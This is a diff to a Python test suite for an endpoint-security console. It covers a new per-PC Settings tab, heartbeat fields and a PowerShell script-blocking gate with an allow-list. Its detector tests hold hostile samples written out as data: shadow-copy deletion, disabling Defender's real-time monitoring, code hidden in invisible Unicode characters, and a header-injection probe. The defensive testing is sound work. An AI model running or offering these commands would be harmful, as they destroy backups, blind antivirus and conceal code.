@@ -93,9 +93,9 @@ def settings_all(client):
 
 def pc_text(client, pc=None):
     """Everything the pages of one PC say: its parts have a page each (Home, Running apps,
-    PC security, Details), and what was just done is said on the first one that is opened."""
+    PC security, Details, Settings), and what was just done is said on the first one that is opened."""
     pc = pc or PC
-    return "".join(client.get(pc + part).text for part in ("", "/apps", "/guard", "/about"))
+    return "".join(client.get(pc + part).text for part in ("", "/apps", "/guard", "/about", "/settings"))
 
 
 def pc_line(client, pc=None):
@@ -362,7 +362,7 @@ check(r.headers["location"] == f"/alerts/{first_alert_id}", "after login the per
 check(f'action="{PC}/kill"' in pc_text(A) and f'action="{PC}/kill"' in A.get(f"/alerts/{first_alert_id}").text,
       "the PC page and the alert's fold offer to stop a program")
 r = post(A, f"{PC}/kill", PC, pid="1234")
-check(r.status_code == 303, "queue-kill returns 303")
+check(r.status_code == 303 and r.headers["location"] == PC + "/settings", "queue-kill returns 303, to the PC's Settings (where the list of steps is)")
 
 # 2) agent pulls pending; server should return exactly one command and flip to running
 r = agent.get("/api/v1/commands/pending", headers=AUTH)
@@ -920,9 +920,10 @@ agent.post(f"/api/v1/commands/{cmds[0]['id']}/data", headers=AUTH, json={"events
 agent.patch(f"/api/v1/commands/{cmds[0]['id']}", headers=AUTH, json={"state": "done", "result": "apps: sent 1"})
 pcpage = pc_text(A)
 check("実行中のアプリの一覧・起動させない・解除" in pcpage and len(list_commands()) <= 3
-      and all(f'href="{PC}{part}"' in pcpage for part in ("", "/log", "/hist", "/apps", "/net", "/guard", "/about"))
-      and f'<a href="{PC}" class="on" aria-current="page">ホーム</a>' in pcpage and f'<a href="{PC}/about" class="on" aria-current="page">くわしい情報</a>' in pcpage,
-      "the PC's pages: its seven parts as tabs, and the list of steps is not filled with the pages' own questions")
+      and all(f'href="{PC}{part}"' in pcpage for part in ("", "/log", "/hist", "/apps", "/net", "/guard", "/about", "/settings"))
+      and f'<a href="{PC}" class="on" aria-current="page">ホーム</a>' in pcpage and f'<a href="{PC}/about" class="on" aria-current="page">くわしい情報</a>' in pcpage
+      and f'<a href="{PC}/settings" class="on" aria-current="page">設定</a>' in pcpage,
+      "the PC's pages: its eight parts as tabs, and the list of steps is not filled with the pages' own questions")
 
 # --- isolate: the warning comes before the command ---
 note_pages = [A.get(PC + "/isolate").text, A.get(PC).text, A.get(f"/alerts/{first_alert_id}").text]
@@ -1016,14 +1017,14 @@ check(n_pending == 1 and agent.get("/api/v1/commands/pending", headers=AUTH).jso
 
 # --- contact shown on endpoints: set in the console, delivered by heartbeat ---
 r = agent.post("/api/v1/heartbeat", headers=AUTH, json={"version": "0.2.0"})
-check(r.status_code == 200 and {k: v for k, v in r.json().items() if k != "open_important"} == {"ok": True, "netblock": "", "contact_name": "", "contact_phone": "", "solo": "0", "ai_invite": "0"},
+check(r.status_code == 200 and {k: v for k, v in r.json().items() if k != "open_important"} == {"ok": True, "netblock": "", "contact_name": "", "contact_phone": "", "solo": "0", "ai_invite": "0", "purpose": "1", "purpose_wish": "", "purpose_ask": "1", "purpose_held": "0"},
       "heartbeat returns an empty contact before one is set")
 r = post(A, "/settings/contact", "/settings", name="佐藤", phone="03-0000-0000")
 check(r.status_code == 303, "save contact -> 303")
 r = agent.post("/api/v1/heartbeat", headers=AUTH, json={"version": "0.2.0"})
 check(r.json().get("contact_name") == "佐藤" and r.json().get("contact_phone") == "03-0000-0000",
       "heartbeat returns the tenant's contact")
-check(set(r.json()) == {"ok", "open_important", "netblock", "contact_name", "contact_phone", "solo", "ai_invite"}, "the heartbeat answer keeps its shape")
+check(set(r.json()) == {"ok", "open_important", "netblock", "contact_name", "contact_phone", "solo", "ai_invite", "purpose", "purpose_wish", "purpose_ask", "purpose_held"}, "the heartbeat answer keeps its shape")
 check("佐藤".encode("utf-8") in r.content, "contact is sent as raw UTF-8 (the agent does not decode \\u escapes)")
 
 # --- a message from the contact: set in the console, delivered by heartbeat while it is up ---
@@ -1046,7 +1047,7 @@ check(len(agent.post("/api/v1/heartbeat", headers=AUTH, json={}).json()["notice"
 post(A, "/settings/notice", "/settings", clear="1", text="まだ残っている文")
 r = agent.post("/api/v1/heartbeat", headers=AUTH, json={"version": "0.2.0"})
 check("notice" not in r.json() and "notice_at" not in r.json(), "taken down: the heartbeat no longer carries it")
-check(set(r.json()) == {"ok", "open_important", "netblock", "contact_name", "contact_phone", "solo", "ai_invite"}, "...and the answer has its old shape again")
+check(set(r.json()) == {"ok", "open_important", "netblock", "contact_name", "contact_phone", "solo", "ai_invite", "purpose", "purpose_wish", "purpose_ask", "purpose_held"}, "...and the answer has its old shape again")
 
 # --- diagnostic information sent from a PC: kept on the PC's page, the newest only ---
 check("診断情報" not in pc_text(A), "no diagnostic information before any was sent")
@@ -1157,6 +1158,41 @@ check(invite(V, "x1@acme.test", "viewer") is None, "viewer cannot invite")
 post(V, f"/settings/members/{v_id}/role", "/settings", role="admin")
 with SessionLocal() as s:
     check(s.get(User, v_id).role == "viewer", "viewer cannot promote themself")
+
+# --- one PC: Details is only read; what can be changed or done is in the tab Settings ---
+A.get(PC), V.get(PC)                             # (the messages of what was done above are shown and gone)
+about, sets = A.get(PC + "/about").text, A.get(PC + "/settings").text
+check(f'action="{PC}/' not in about and "<form" not in about.split("</nav>")[-1] and "専門家向けの操作" not in about
+      and "パソコン名" in about and "確かめ方と、集める情報" in about and f'href="{PC}/settings"' in about.split("</nav>")[-1],
+      "Details has nothing to change: what is read stays, and it says where the settings are")
+check(all(f'action="{PC}{part}"' in sets for part in ("/name", "/purpose", "/update-first", "/isolate", "/kill", "/remove"))
+      and all(f'id="{k}"' in sets for k in ("name", "purpose", "first", "expert", "remove")) and 'value="鈴木(経理)"' in sets
+      and sets.count('name="csrf"') >= 6 and not [w for w in JARGON if w in visible(sets)],
+      "Settings has them: who uses the PC, taking a new version first, the steps for a specialist, taking it off the list")
+r1 = post(A, f"{PC}/name", PC + "/settings", display_name="鈴木(経理)")
+said = A.get(r1.headers["location"]).text
+r2 = post(A, f"{PC}/update-first", PC + "/settings")
+r3 = post(A, f"{PC}/kill", PC + "/settings", pid="4")
+r4 = A.post(f"{PC}/remove", data={"sure": "1", "csrf": "wrong"}, follow_redirects=False)
+check([r.status_code for r in (r1, r2, r3, r4)] == [303] * 4 and [r.headers["location"] for r in (r1, r2, r3)] == [PC + "/settings"] * 3
+      and r4.headers["location"] == PC + "/settings#remove" and "使っている人の名前を保存しました" in said
+      and agent.get("/api/v1/commands/pending", headers=AUTH).json() == [],
+      "what is changed there comes back there (nothing is sent back to Details)")
+vs = V.get(PC + "/settings").text
+rv = post(V, f"{PC}/name", PC + "/settings", display_name="viewer-was-here")
+with SessionLocal() as s:
+    check("設定を変えられるのは管理者だけです" in vs and "通常の業務" in vs and f'action="{PC}/' not in vs and "鈴木(経理)" in vs
+          and "ほかのパソコンと同じときに受け取る" in vs and "/remove" not in vs and "/kill" not in vs
+          and rv.headers["location"] == PC + "/settings" and s.get(Agent, agent_ui_id).display_name == "鈴木(経理)"
+          and "この操作は管理者だけができます" in V.get(PC + "/settings").text,
+          "a viewer sees how the PC is set, without the forms, and a hand-made request changes nothing")
+r = B.get(PC + "/settings", follow_redirects=False)
+check(r.status_code == 303 and r.headers["location"] == "/pcs" and "鈴木(経理)" not in B.get("/pcs").text,
+      "another organization cannot open this PC's Settings")
+js = A.get("/static/app.js").text
+check('first: "/settings#first"' in js and 'purpose: "/settings#purpose"' in js and 'remove: "/settings#remove"' in js and '"/about#first"' not in js and '"/about#remove"' not in js,
+      "a link to where the settings were (…/about#first, /pcs/7#remove) is taken to the tab Settings")
+A.get(PC), V.get(PC)
 
 # ------------------------------------------------------------------ personal setup links
 inst_dir = pathlib.Path(tempfile.mkdtemp(prefix="sd-installer-"))
@@ -1710,7 +1746,7 @@ import json as _json  # noqa: E402
 from app import rollout  # noqa: E402
 from tools import rollout as rollout_tool  # noqa: E402
 HB = {"version": "1.0.2", "sensor": "kernel", "rules": "2026.12.26.1", "update": ""}
-BASE = {"ok", "open_important", "netblock", "contact_name", "contact_phone", "solo", "ai_invite"}
+BASE = {"ok", "open_important", "netblock", "contact_name", "contact_phone", "solo", "ai_invite", "purpose", "purpose_wish", "purpose_ask", "purpose_held"}
 AUTH_B = {"Authorization": f"Bearer {keyB}"}
 
 
@@ -1727,7 +1763,7 @@ try:
     new_rules = b"MZ the next rules " * 900
     (inst_dir / "sheepdog-setup-1.0.3.exe").write_bytes(new_exe)
     (inst_dir / "sheepdog-rules-2026.12.27.1.dll").write_bytes(new_rules)
-    check(set(beat()) == BASE, "a release lying in the folder is offered to no PC: nothing says it is being rolled out")
+    check(set(beat()) - {"gate"} == BASE, "a release lying in the folder is offered to no PC: nothing says it is being rolled out")
     with SessionLocal() as s:
         a_pc = s.get(Agent, agent_ui_id)
         check(a_pc.rules_version == "2026.12.26.1" and a_pc.update_note == "" and a_pc.update_first == 0
@@ -1744,17 +1780,17 @@ try:
           and _json.loads((inst_dir / "rollout.json").read_text())["installer"] == {"version": "1.0.3", "to": "first"},
           "the tool writes the roll-out: 1.0.3 to the PCs that go first")
 
-    check(set(beat()) == BASE and set(beat(AUTH_B)) == BASE, "rolled out to 'first': a PC nobody marked is offered nothing")
+    check(set(beat()) - {"gate"} == BASE and set(beat(AUTH_B)) - {"gate"} == BASE, "rolled out to 'first': a PC nobody marked is offered nothing")
     r = post(A, f"{PC}/update-first", PC, first="1")
     check(r.status_code == 303 and "ほかのパソコンより先に受け取ります" in pc_text(A), "an administrator marks a PC to go first")
     j = beat()
-    check(set(j) == BASE | {"upd_version", "upd_sha256", "upd_size"} and j["upd_version"] == "1.0.3"
+    check(set(j) - {"gate"} == BASE | {"upd_version", "upd_sha256", "upd_size"} and j["upd_version"] == "1.0.3"
           and j["upd_sha256"] == hashlib.sha256(new_exe).hexdigest() and j["upd_size"] == str(len(new_exe)),
           "the marked PC is offered the installer: version, hash and size, all as text")
-    check(set(beat(AUTH_B)) == BASE, "the other organization's PC still is not")
-    check(set(beat(version="1.0.3")) == BASE and set(beat(version="1.1.0")) == BASE,
+    check(set(beat(AUTH_B)) - {"gate"} == BASE, "the other organization's PC still is not")
+    check(set(beat(version="1.0.3")) - {"gate"} == BASE and set(beat(version="1.1.0")) - {"gate"} == BASE,
           "a PC that already has that version, or a newer one, is offered nothing")
-    check(set(beat(version="")) == BASE and set(beat(version="dev")) == BASE,
+    check(set(beat(version="")) - {"gate"} == BASE and set(beat(version="dev")) - {"gate"} == BASE,
           "a PC that does not say a usable version is offered nothing")
     check("upd_version" in beat(version="1.0.2.5") and "upd_version" in beat(version="0.9"), "an older one is (1.0.2.5 < 1.0.3)")
 
@@ -1794,7 +1830,7 @@ try:
           and not [w for w in JARGON if w in visible(html)], "the settings page says PCs update by themselves, without jargon")
     r = post(A, "/settings/update", "/settings", auto="0")
     check(r.status_code == 303 and "自動で新しくするのを止めています" in settings_all(A), "an administrator switches it off")
-    check(set(beat()) == BASE and agent.get("/api/v1/update/installer?version=1.0.3", headers=AUTH).status_code == 404
+    check(set(beat()) - {"gate"} == BASE and agent.get("/api/v1/update/installer?version=1.0.3", headers=AUTH).status_code == 404
           and "upd_version" in beat(AUTH_B), "that organization's PCs are offered nothing and can fetch nothing; others are not affected")
     check("自動では受け取りません" in pc_text(A) and "update-first" not in pc_text(A), "the PC's page says so, and offers no 'go first'")
     r = post(V, "/settings/update", "/settings", auto="1")
@@ -1838,6 +1874,38 @@ try:
     check(rollout_tool.main(["--dir", str(inst_dir), "rules", "stop"]) == 0 and "rules_version" not in beat()
           and "upd_version" in beat(), "'stop' ends one roll-out and leaves the other")
 
+    # our part in PowerShell: on, unless it is switched off for every PC
+    check(beat().get("gate") == "on" and rollout_tool.main(["--dir", str(inst_dir), "gate", "off"]) == 0 and beat().get("gate") == "off"
+          and beat(AUTH_B).get("gate") == "off" and "upd_version" in beat(), "the part in PowerShell is switched off for every PC, and nothing else is")
+    check(rollout_tool.main(["--dir", str(inst_dir), "gate", "maybe"]) == 2 and rollout_tool.main(["--dir", str(inst_dir), "gate", "on"]) == 0
+          and beat().get("gate") == "on", "...and on again")
+    # ...and it stops scripts where that is said, on PCs that said they can; the others go on counting
+    gate_set = lambda *w: rollout_tool.main(["--dir", str(inst_dir), "gate", *w])  # noqa: E731
+    def first(on):
+        with SessionLocal() as s:
+            s.get(Agent, agent_ui_id).update_first = on
+            s.commit()
+    with SessionLocal() as s:
+        _was_first = s.get(Agent, agent_ui_id).update_first
+    first(0)
+    check(gate_set("stop") == 2 and gate_set("on", "all") == 2 and gate_set("stop", "x") == 2 and beat(gate=1).get("gate") == "on", "'stop' needs to be told for whom, and nothing else takes that")
+    check("gate_allow" not in beat() and beat(gate=1).get("gate_allow") == "", "the list of scripts that are let run goes to a PC that knows of it, also when it is empty")
+    check(gate_set("stop", "first") == 0 and beat(gate=1)["gate"] == "on" and beat(AUTH_B, gate=1)["gate"] == "on", "stop for the first ones: a PC nobody marked counts")
+    first(1)
+    check(beat(gate=1)["gate"] == "stop" and beat()["gate"] == "on" and beat(AUTH_B, gate=1)["gate"] == "on", "...the marked one stops them, and not with a version that cannot")
+    check(gate_set("stop", "all") == 0 and beat(gate=1)["gate"] == "stop" and beat(AUTH_B, gate=1)["gate"] == "stop", "stop for all")
+    check(rollout.gate() == {"gate": "on"} and rollout.gate(None, True) == {"gate": "on"} and "stop -> all" in rollout.gate_word(), "a PC used without registering only counts: nobody could let its script run again")
+    _keep = _json.loads((inst_dir / "rollout.json").read_text())
+    for bad in ({"gate": "stop"}, {"gate": "stop", "gate_to": "everybody"}, {"gate": "STOP", "gate_to": "all"}):
+        (inst_dir / "rollout.json").write_text(_json.dumps({**{k: v for k, v in _keep.items() if not k.startswith("gate")}, **bad}))
+        check(beat(gate=1)["gate"] == "on", f"a word that is not exact stops nothing: {bad}")
+    check(gate_set("off") == 0 and beat(gate=1)["gate"] == "off" and gate_set("on") == 0 and beat(gate=1)["gate"] == "on" and "gate_to" not in _json.loads((inst_dir / "rollout.json").read_text()), "off and on take it back")
+    first(_was_first)
+    _keep = (inst_dir / "rollout.json").read_text()
+    (inst_dir / "rollout.json").write_text("{not json")
+    check("gate" not in beat(), "a file that cannot be read says nothing about it")
+    (inst_dir / "rollout.json").write_text(_keep)
+
     # the set for registered PCs: the rules of the same name and a few more, one higher in the last number
     more_rules = b"MZ the next rules and more " * 900
     (inst_dir / "sheepdog-rules-2026.12.27.2.dll").write_bytes(new_rules)
@@ -1861,6 +1929,16 @@ try:
     post(A, "/settings/update", "/settings", auto="1")
     rollout_tool.main(["--dir", str(inst_dir), "rules", "stop"])
     check("rules_version" not in beat(rules="2026.12.27.2"), "'stop' stops that too")
+    # a date with zeros in it: the PC compares the version with the one in the rules file letter by letter
+    for end, body in ((".dll", new_rules), ("-registered.dll", more_rules)):
+        (inst_dir / f"sheepdog-rules-2027.01.01.2{end}").write_bytes(body)
+    rollout_tool.main(["--dir", str(inst_dir), "rules", "2027.01.01.2", "first"])
+    check(beat()["rules_version"] == "2027.01.01.3" and beat(AUTH_B, rules="2027.01.01.2")["rules_version"] == "2027.01.01.3"
+          and agent.get("/api/v1/update/rules?version=2027.01.01.3", headers=AUTH).content == more_rules
+          and "rules_version" not in beat(rules="2027.01.01.3"), "the version is written as the rules write it: 2027.01.01.3, not 2027.1.1.3")
+    rollout_tool.main(["--dir", str(inst_dir), "rules", "stop"])
+    for end in (".dll", "-registered.dll"):
+        (inst_dir / f"sheepdog-rules-2027.01.01.2{end}").unlink()
 
     # a PC used without registering: told of updates by the number it made for itself, and nothing else
     from app.models import LocalPc
@@ -1923,10 +2001,10 @@ try:
                 '{"installer": {"version": "1.0.9", "to": "all"}}', '{"installer": {"version": "../x", "to": "all"}}'):
         (inst_dir / "rollout.json").write_text(bad, encoding="utf-8")
         os.utime(inst_dir / "rollout.json", ns=(next(_tick) * 10**9, next(_tick) * 10**9))
-        check(set(beat()) == BASE, f"a roll-out file that cannot be read exactly offers nothing: {bad[:40]}")
+        check(set(beat()) - {"gate"} == BASE, f"a roll-out file that cannot be read exactly offers nothing: {bad[:40]}")
     (inst_dir / "rollout.json").unlink()
     (inst_dir / "sheepdog-setup-1.0.5.exe").write_bytes(b"<html>saved the wrong thing</html>")
-    check(rollout_tool.main(["--dir", str(inst_dir), "installer", "1.0.5", "all"]) == 1 and set(beat()) == BASE,
+    check(rollout_tool.main(["--dir", str(inst_dir), "installer", "1.0.5", "all"]) == 1 and set(beat()) - {"gate"} == BASE,
           "a file that is not what its name says is not rolled out")
 
     # what the PC says about its last attempt
@@ -1952,7 +2030,7 @@ try:
 finally:
     settings.installer_dir = ""
     shutil.rmtree(inst_dir, ignore_errors=True)
-check(set(beat()) == BASE, "with no installer folder nothing is offered")
+check(set(beat()) - {"gate"} == BASE, "with no installer folder nothing is offered")
 
 # --- what the review of the inputs found ---
 r = anon.get("/setup/x%3Fy%0d%0aSet-Cookie:a/installer", follow_redirects=False)
@@ -2103,7 +2181,8 @@ r2 = post(B, f"/pcs/{id4}/remove", "/pcs", sure="1")
 r3 = A.post(f"/pcs/{id4}/remove", data={"sure": "1", "csrf": "wrong"}, follow_redirects=False)
 r4 = post(A, f"/pcs/{id4}/remove", f"/pcs/{id4}")
 with SessionLocal() as s:
-    check(s.get(Agent, id4).removed_at is None and "/remove" not in pc_text(V, f"/pcs/{id4}") and f'action="/pcs/{id4}/remove"' in A.get(f"/pcs/{id4}/about").text,
+    check(s.get(Agent, id4).removed_at is None and "/remove" not in pc_text(V, f"/pcs/{id4}") and f'action="/pcs/{id4}/remove"' in A.get(f"/pcs/{id4}/settings").text
+          and r4.headers["location"] == f"/pcs/{id4}/settings#remove",
           "a viewer, another organization, a wrong token or a missing tick take nothing off the list")
 with SessionLocal() as s:
     s.add(Alert(tenant_id=a_tid, agent_id=id1, rule_id="dup_probe2", title="t", level="high", ts="2026-07-06T06:00:00.901Z"))
@@ -2551,12 +2630,92 @@ check(got["blocked"] is None and pv.clean_net([NET])["blocked"] is None
       "what a PC says it blocks is read strictly: no list is no list, an entry has only what an entry has, and only the contact's entries are kept")
 for c in pending():
     agent.patch(f"/api/v1/commands/{c['id']}", headers=AUTH, json={"state": "done", "result": "view: sent state"})
-steps = A.get(PC + "/about").text
+steps = A.get(PC + "/settings").text
 check("view" not in shown(steps) and "専門家向けの操作" in steps, "the list of steps on the PC's page is not filled with the pages' own questions")
 db_set(Agent, (Agent.id == agent_ui_id,), version=version_before)
 
 # --- Treat as no problem from now on: the same thing by the same program is not put before a person again (app/quiet.py) ---
 from app import quiet as qt  # noqa: E402
+# --- a PowerShell script stopped before it ran: what is said, and 「このスクリプトは止めない」 (app/gateallow.py) ---
+from app import gateallow  # noqa: E402
+from app.models import GateAllow  # noqa: E402
+ratelimit._buckets.clear()
+SHA = "ab" * 32
+def stopped_script(act=3, sha=SHA, n=1, rule="ps_script_shadow_delete", **more):
+    f = {"Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "ProcessId": "4242", "ScriptPath": "C:\\仕事\\backup.ps1",
+         "ScriptHash": sha, "ScriptBlockText": " gwmi win32_shadowcopy | % { $_.delete() } <b>", "ParentImage": "C:\\Windows\\explorer.exe", **more}
+    return {"time": f"2026-07-07T05:00:00.{n:03d}Z", "host": "WIN-A", "rule_id": rule, "title": "PowerShell script deletes shadow copies",
+            "level": "high", "category": "ps_script", "act": act, "fields": {k: v for k, v in f.items() if v}}
+def last_id():
+    with SessionLocal() as s:
+        return s.query(Alert).order_by(Alert.id.desc()).first().id
+def n_allow():
+    with SessionLocal() as s:
+        return s.query(GateAllow).count()
+def list_of(auth=AUTH):
+    r = agent.post("/api/v1/heartbeat", headers=auth, json={**HB, "gate": 1})
+    return r.json()["gate_allow"]
+ingest(key, stopped_script())
+ga_id = last_id()
+with SessionLocal() as s:
+    check(s.get(Alert, ga_id).act == 3, "what the PC did about a script is kept")
+page = A.get(f"/alerts/{ga_id}").text
+check("スクリプトを動く前に止め、動かそうとしたアプリも閉じました。" in page and "動く前に" in page and "ブロック" in page and "このスクリプトは止めない" in page
+      and f'href="/alerts/{ga_id}/allow"' in page and f'action="/alerts/{ga_id}/allow"' not in page and not [w for w in JARGON if w in visible(page.split("<details")[0])],
+      "the notice says so, and leads to a page before the script is let run: it has no button for it")
+check(f'href="/alerts/{ga_id}/allow"' not in V.get(f"/alerts/{ga_id}").text and "管理者だけ" in V.get(f"/alerts/{ga_id}/allow").text
+      and post(V, f"/alerts/{ga_id}/allow", f"/alerts/{ga_id}").status_code == 303 and "見つかりません" in B.get(f"/alerts/{ga_id}/allow").text
+      and post(B, f"/alerts/{ga_id}/allow", "/alerts").status_code == 303
+      and TestClient(app).post(f"/alerts/{ga_id}/allow", data={}, follow_redirects=False).headers["location"] == "/login"
+      and A.post(f"/alerts/{ga_id}/allow", data={"csrf": "nope"}, follow_redirects=False).status_code == 303 and n_allow() == 0,
+      "only an administrator of that organization can, and not without the page's token")
+conf = A.get(f"/alerts/{ga_id}/allow").text
+check("これから止めないようにしますか" in conf and "win32_shadowcopy" in conf and "&lt;b&gt;" in conf and "C:\\仕事\\backup.ps1" in conf and "explorer.exe" in conf and "言われたものは" in conf
+      and 'name="scope" value="pc" checked' in conf and not [w for w in JARGON if w in visible(conf)], "the step before: what it was stopped for, from where, and a word about being talked into it")
+r = post(A, f"/alerts/{ga_id}/allow", f"/alerts/{ga_id}/allow", scope="pc", note="会計\nソフト")
+with SessionLocal() as s:
+    g = s.query(GateAllow).one()
+    check(r.status_code == 303 and (g.agent_id, g.tenant_id, g.sha256, g.rule_id, g.path, g.note) == (agent_ui_id, a_tid, SHA, "ps_script_shadow_delete", "C:\\仕事\\backup.ps1", "会計ソフト"), "made, for that PC")
+check(list_of() == SHA and list_of(AUTH_B) == "", "the PC hears of it with its next answer, another organization's does not")
+page = A.get(f"/alerts/{ga_id}").text
+check("このスクリプトは止めません" in page and f"/allow/{g.id}/revoke" in page and f'href="/alerts/{ga_id}/allow"' not in page, "the notice says that it is let run")
+r = post(A, f"/alerts/{ga_id}/allow", f"/alerts/{ga_id}", scope="all")
+check(n_allow() == 1, "the same one is not made twice")
+page = A.get("/alerts?show=quiet").text
+check("止めないスクリプト" in page and "backup.ps1" in page and "会計ソフト" in page and "止めないスクリプト" not in B.get("/alerts?show=quiet").text, "the list has it, for that organization")
+post(B, f"/allow/{g.id}/revoke", "/alerts?show=quiet"); post(V, f"/allow/{g.id}/revoke", "/alerts?show=quiet")
+check(n_allow() == 1, "nobody else takes it back")
+r = post(A, f"/allow/{g.id}/revoke", "/alerts?show=quiet")
+check(r.status_code == 303 and n_allow() == 0 and list_of() == "", "taken back: the PC's list is empty again")
+post(A, f"/alerts/{ga_id}/allow", f"/alerts/{ga_id}/allow", scope="all")
+with SessionLocal() as s:
+    check(s.query(GateAllow).one().agent_id is None and list_of() == SHA, "...or for all PCs")
+    s.query(GateAllow).delete()
+    s.commit()
+for i, (why, al) in enumerate((("too long", stopped_script(sha="", n=2, ScriptCut="yes")), ("not a fingerprint", stopped_script(sha="AB" * 32, n=3)), ("only recorded", stopped_script(act=0, n=4)),
+                               ("another rule", stopped_script(rule="office_child_script", n=5)))):
+    ingest(key, al)
+    x = last_id()
+    post(A, f"/alerts/{x}/allow", f"/alerts/{x}", scope="all")
+    check(n_allow() == 0 and f'href="/alerts/{x}/allow"' not in A.get(f"/alerts/{x}").text, f"no script to let run: {why}")
+ingest(key, stopped_script(act=7, n=6), stopped_script(act=4, n=7, sha="cd" * 32, ScriptPath=""))
+with SessionLocal() as s:
+    two = s.query(Alert).order_by(Alert.id.desc()).limit(2).all()
+    two.reverse()
+    check([a.act for a in two] == [0, 4], "what is no word of ours is not kept")
+    from app.plain import stopped as _stopped
+    check(not _stopped(two[1]) and _stopped(s.get(Alert, ga_id)), "where the program goes on, it counts as not stopped: a dangerous one waits for a person")
+    from app import attention as _att
+    st = _att.steps(s, a_tid, [s.get(Alert, ga_id), two[1]])
+    check([(x["head"], x["sub"], x["st"]) for k in (ga_id, two[1].id) for x in st[k]["steps"][1:2]] == [("ブロック", "動く前に", "blk"), ("ブロック", "スクリプトだけ", "blk")], "its step says when")
+    page = A.get(f"/alerts/{ga_id}").text
+    check("動かそうとしたアプリは開いたままです" in page, "...and the notice, that the program is still open")
+    check(page.count("/allow\"") == 2 and f'href="/alerts/{ga_id}/allow"' in page and f'href="/alerts/{two[1].id}/allow"' in page and "ファイルのないスクリプト" in page and "長くて全部を" in page,
+          "a notice with several scripts in it: each of them once, and which cannot be let run")
+    for a in s.query(Alert).filter(Alert.ts.like("2026-07-07T05:00:00%")):
+        s.delete(a)
+    s.commit()
+
 from app.models import Quiet  # noqa: E402
 ratelimit._buckets.clear()
 _qtick = iter(range(1, 1000))
@@ -2869,7 +3028,7 @@ asked_keys = [k for c in cmds for k in c[2].split()[1:]]
 check(len(cmds) == ic.COMMANDS_AT_ONCE and all(len(c[2]) <= 255 and len(c[2].split()) - 1 <= ic.PER_COMMAND for c in cmds)
       and len(set(asked_keys)) == ic.COMMANDS_AT_ONCE * ic.PER_COMMAND and set(asked_keys) <= {ic.key_of(r["p"]) for r in many},
       "a long list: a few questions at a time, each short enough for its column")
-steps = A.get(PC + "/about").text
+steps = A.get(PC + "/settings").text
 check("icons" not in shown(steps), "the list of steps on the PC's page is not filled with the questions about pictures")
 drain()
 check(icon_cmds() == [], "answered, they are gone")
@@ -3054,6 +3213,35 @@ check(not any(decode.unpack(c).found for c in (
     "certutil -hashfile a.exe SHA256 e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855",
     "node -e somefile.txt", "powershell " + "a" * 9000, "")),
     "an ordinary command, an address, a hash, a long word: nothing is 'unpacked' out of them")
+from app import known as KN9, purpose as PU0, quiet as QT9  # noqa: E402
+# characters that draw nothing: read back, taken out before a word is looked for, never settled by itself
+unseen = lambda t: "".join(chr(0xE0100 + b - 16) if b >= 16 else chr(0xFE00 + b) for b in t.encode())
+d = decode.unpack(f"node -e \"eval(dec('{unseen(CRADLE)}'))\"")
+check([(l.how, l.text) for l in d.layers] == [(decode.HOW_UNSEEN, CRADLE), (decode.HOW_SEEN, "node -e \"eval(dec(''))\"")] and not d.unreadable,
+      "a part written in variation selectors, which shows nothing on a screen, is put back")
+hid_bits = "".join("\u3164" if b == "1" else "\uffa0" for c in b"alert('harmless')" for b in f"{c:08b}")
+check(decode.unpack(f"x '{hid_bits}'").layers[0].text == "alert('harmless')"
+      and decode.unpack("x '" + "".join(chr(0xE0000 + ord(c)) for c in "say nothing of this") + "'").layers[0].text == "say nothing of this",
+      "...and one written in two fillers as 0 and 1, and one in tags")
+d = decode.unpack("x '" + "".join(chr(0xE0100 + i * 37 % 240) for i in range(60)) + "'")
+check(d.unreadable and not any(l.how == decode.HOW_UNSEEN for l in d.layers), "...a long row that says nothing readable is said to be unreadable")
+split = "powershell ('vssad\u200bmin del\u200bete shadows /all; Set-Mp\u200bPreference -DisableRealtimeMonitoring 1' -replace [char]0x200b,'')"
+check(decode.does({"CommandLine": split}) == ["blind", "destroy"] and not decode.calm({"CommandLine": split})
+      and decode.unpack(split).layers[0].how == decode.HOW_SEEN, "a word cut in two by a character that cannot be seen is found all the same")
+check(not decode.unpack("cmd /c echo \u2714\ufe0f \U0001F468\u200d\U0001F469 \U0001F3F4\U000E0067\U000E0062\U000E0065\U000E006E\U000E0067\U000E007F").unreadable
+      and not decode.unpack("cmd /c echo \u2714\ufe0f \U0001F468\u200d\U0001F469").found, "an emoji is not something hidden")
+hid_file = {"Image": r"C:\Users\a\AppData\Local\Programs\Microsoft VS Code\Code.exe", "Signer": "Microsoft Corporation",
+            "TargetFilename": r"C:\Users\a\.vscode\extensions\x.y-1.0.0\extension.js", "Hidden": "long", "HiddenRun": "900", "RunsText": "yes"}
+check(PU0.risky(hid_file) and PU0.by_dev_app(hid_file) and decode.hides({"CommandLine": "node -e '" + unseen("x" * 40) + "'"})
+      and not decode.hides({"CommandLine": "node a.js"}) and not decode.calm(hid_file),
+      "a file with hidden text, written by a development app: a PC used for development does not settle it by itself")
+check(KN9.heavy("invisible_code_runs", "medium") and not QT9.can_except("medium", "invisible_code_file") and QT9.can_except("medium", "ps_encoded"),
+      "...nor is it settled because it was fine before, nor can the program that wrote it be excepted")
+check({"invisible_code_runs", "invisible_code_file", "invisible_code_spread", "invisible_code_command"} <= set(RULE_TEXTS), "the four rules have their sentences")
+scr = {"ps_script_defender_disable", "ps_script_shadow_delete", "ps_script_log_clear", "ps_script_credential_dump", "ps_script_amsi_off", "ps_script_download_run"}
+check(scr <= set(RULE_TEXTS) and all(KN9.heavy(r, "medium") and not QT9.can_except("medium", r) for r in scr)
+      and not KN9.heavy("script_from_download", "medium"),
+      "what a script did: six rules with their sentences, none settled because it was fine before, and PowerShell itself cannot be excepted")
 long_cmd = "powershell.exe -NoProfile -EncodedCommand " + enc16("Write-Host 'x'; " * 200)
 d = decode.unpack(long_cmd[:decode.RECORD_MAX])
 check(d.cut and d.layers[0].cut and d.layers[0].text.startswith("Write-Host 'x'; Write-Host 'x';"),
@@ -3206,9 +3394,10 @@ try:
     safe_id = newest_ai_alert()
     page = AI.get(f"/alerts/{safe_id}").text
     with SessionLocal() as s:
-        check(len(sent) == 3 and "問題のない操作に見えます" in page and "使っている人に確かめてから片づけてください" in page
-              and "命令の全部は読めていません" in page and "命令の一部しか読めなかったためです" in page and s.get(Alert, safe_id).status == "open",
-              "\"safe\" of a command that could be read only in part: shown with the reminder to confirm, and nothing is settled")
+        check(len(sent) == 3 and "問題のない操作に見えます" in page
+              and "命令の全部は読めていません" in page and "はっきりした危険は見つからなかったので、対応済みにしました" in page
